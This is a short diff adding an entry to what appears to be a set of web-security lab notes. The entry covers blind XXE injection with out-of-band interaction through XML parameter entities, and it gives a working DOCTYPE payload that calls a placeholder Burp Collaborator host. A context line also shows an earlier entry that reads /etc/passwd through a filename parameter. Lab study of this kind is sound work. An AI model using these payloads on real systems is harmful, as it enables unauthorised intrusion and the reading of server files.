@@ -61,3 +61,16 @@ filename=/etc/passwd
 ```
 
 ---
+
+## XXE injection
+
+### Blind XXE with out-of-band interaction via XML parameter entities
+
+**Methodology:** Entity references are blocked, but parameter entities (`%`) work; define one pointing at Burp Collaborator to confirm blind OOB interaction.
+
+**Payload(s):**
+```
+<!DOCTYPE stockCheck [<!ENTITY % xxe SYSTEM "http://BURP-COLLABORATOR-SUBDOMAIN"> %xxe; ]>
+```
+
+---
